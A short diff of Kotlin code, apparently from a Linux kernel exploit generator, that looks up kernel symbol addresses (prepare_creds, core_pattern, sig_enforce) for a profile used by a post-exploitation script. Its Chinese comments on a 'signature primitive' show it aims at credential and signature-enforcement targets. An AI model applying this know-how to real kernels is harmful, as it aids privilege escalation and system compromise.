@@ -73,7 +73,6 @@ internal object Ek53361Gen {
         val creds = sym["prepare_creds"] ?: return null
         val skb = sym["sock_alloc_send_pskb"] ?: return null
         val target = sym["core_pattern"] ?: return null
-        // 9.533：签名原语锚点。sig_enforce 是 static bool，不是所有内核都留着符号
         // （6.6.139-g160d27 就没有，说明那份配置根本没编 CONFIG_MODULE_SIG_FORCE 的 param）。
         // 有就写进 profile，没有就不写 —— post.sh 读到空会打 SIG_PRIM=no_anchor 并跳过原语，
         // 绝不会拿着 0 地址去写。
@@ -135,7 +134,6 @@ internal object Ek53361Gen {
 
     private fun put(m: MutableMap<String, Long>, name: String, hexAddr: String) {
         if (m.containsKey(name)) return
-        // 9.538: 内核地址 fffffffc... 超过 Long.MAX_VALUE，toLongOrNull(16) 会溢出返回 null；
         // 用 BigInteger.longValue() 取低 64 位补码，Long.toHexString() 能原样还原。
         val h = hexAddr.removePrefix("0x").removePrefix("0X")
         val v: Long = try {
